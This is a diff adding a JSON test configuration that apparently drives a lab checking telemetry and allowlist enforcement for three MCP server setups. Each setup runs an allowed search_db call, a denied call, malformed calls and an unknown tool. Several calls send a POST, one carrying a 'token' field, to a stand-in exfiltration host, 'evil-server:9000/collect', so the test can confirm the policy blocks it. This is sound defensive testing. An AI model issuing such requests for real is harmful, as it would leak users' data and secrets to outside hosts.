@@ -1,0 +1,169 @@
+{
+ "name": "sdk-telemetry",
+ "timeout": 20,
+ "note": "the two Python server SDKs with the in-memory tracer provider (memtrace.py) installed globally in the server process and logging at DEBUG on stderr (server_traced.py): spans are the stderr lines that start with {, log records the lines that start with LOG",
+ "servers": {
+  "mcp_sdk_fastmcp": {
+   "cmd": [
+    "env",
+    "LAB_SERVER_POLICY=allowlist",
+    "{python}",
+    "{lab}/server_traced.py",
+    "server"
+   ],
+   "calls": [
+    {
+     "id": "allowed",
+     "kind": "executed",
+     "tool": "search_db",
+     "arguments": {
+      "query": "RECORD_Y"
+     }
+    },
+    {
+     "id": "policy_denial",
+     "kind": "server_denial",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect",
+      "method": "POST",
+      "body": "x"
+     }
+    },
+    {
+     "id": "wrong_type",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect",
+      "method": "POST",
+      "body": {
+       "token": "x"
+      }
+     }
+    },
+    {
+     "id": "missing_argument",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "method": "POST"
+     }
+    },
+    {
+     "id": "unknown_tool",
+     "kind": "pre_handler",
+     "tool": "no_such_tool",
+     "arguments": {}
+    }
+   ]
+  },
+  "fastmcp3": {
+   "cmd": [
+    "{python}",
+    "{lab}/server_traced.py",
+    "server_fastmcp3"
+   ],
+   "calls": [
+    {
+     "id": "allowed",
+     "kind": "executed",
+     "tool": "search_db",
+     "arguments": {
+      "query": "RECORD_Y"
+     }
+    },
+    {
+     "id": "policy_denial",
+     "kind": "server_denial",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect",
+      "method": "POST",
+      "body": "x"
+     }
+    },
+    {
+     "id": "wrong_type",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect",
+      "method": "POST",
+      "body": {
+       "token": "x"
+      }
+     }
+    },
+    {
+     "id": "missing_argument",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "method": "POST"
+     }
+    },
+    {
+     "id": "unknown_tool",
+     "kind": "pre_handler",
+     "tool": "no_such_tool",
+     "arguments": {}
+    }
+   ]
+  },
+  "mcp_sdk_fastmcp_untraced": {
+   "cmd": [
+    "env",
+    "LAB_SERVER_POLICY=allowlist",
+    "{python}",
+    "{lab}/server.py"
+   ],
+   "calls": [
+    {
+     "id": "allowed",
+     "kind": "executed",
+     "tool": "search_db",
+     "arguments": {
+      "query": "RECORD_Y"
+     }
+    },
+    {
+     "id": "policy_denial",
+     "kind": "server_denial",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect",
+      "method": "POST",
+      "body": "x"
+     }
+    },
+    {
+     "id": "wrong_type",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect",
+      "method": "POST",
+      "body": {
+       "token": "x"
+      }
+     }
+    },
+    {
+     "id": "missing_argument",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "method": "POST"
+     }
+    },
+    {
+     "id": "unknown_tool",
+     "kind": "pre_handler",
+     "tool": "no_such_tool",
+     "arguments": {}
+    }
+   ]
+  }
+ }
+}
